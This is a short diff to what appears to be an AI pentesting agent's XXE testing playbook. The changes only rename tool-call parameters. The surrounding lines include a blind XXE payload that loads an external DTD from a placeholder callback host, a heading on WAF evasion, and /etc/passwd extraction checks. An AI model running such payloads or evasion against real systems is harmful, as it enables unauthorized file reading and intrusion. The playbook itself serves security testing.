@@ -190,7 +190,7 @@ Never attempt to execute external network CLI tools when testing blind XXE:
   <!DOCTYPE test [ <!ENTITY % dtd SYSTEM "http://YOUR_CALLBACK_DOMAIN/eval.dtd"> %dtd; ]>
   ```
 - Send the XML payload via Caido `repeat_request`.
-- Verify out-of-band interaction using `check_callback_hits(token=callback_token)`.
+- Verify out-of-band interaction using `check_callback_hits(token_filter=callback_token)`.
 
 ### 2. Autonomous WAF Evasion & XML Encoding Manipulation
 Enterprise WAFs (AWS WAF, Cloudflare) scan for the literal string `<!DOCTYPE` or `SYSTEM` in UTF-8:
@@ -209,7 +209,7 @@ Enterprise WAFs (AWS WAF, Cloudflare) scan for the literal string `<!DOCTYPE` or
 
 ### 3. Deterministic File Extraction Verification
 - When extracting local system files via reflected XML endpoints:
-  - Invoke `verify_canary_or_math(response_body=resp_text, expected_file_signature="etc_passwd")`.
+  - Invoke `verify_canary_or_math(probe_request_id=probe_id, baseline_request_id=base_id, signature_type="etc_passwd")` (or pass `probe_body=resp_text, signature_type="etc_passwd"`).
   - The tool deterministically checks for root account definitions (`root:x:0:0:`), providing indisputable evidence in the final report.
 
 ## Testing Methodology
